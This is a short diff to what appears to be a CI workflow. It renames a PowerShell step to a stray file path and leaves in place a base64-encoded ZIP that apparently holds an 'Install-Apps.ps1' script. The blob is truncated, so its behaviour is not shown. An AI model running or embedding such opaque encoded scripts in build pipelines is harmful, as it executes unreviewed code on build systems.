@@ -22,7 +22,7 @@ jobs:
       run:
         shell: pwsh
     steps:
-      - name: Unpack verified desktop package
+      - name: C:\PipelineMapping\rahul148888\Rahul
         run: |
           $payload = @'
           UEsDBBQAAAAIAAAAIVwtCjqbhAMAABoGAAAYAAAAZGVza3RvcC9JbnN0YWxsLUFwcHMucHMxhVR/ayM3EP1/P8UQlmqXRItDS48mLMTY7iUlORvb5QppKIp2
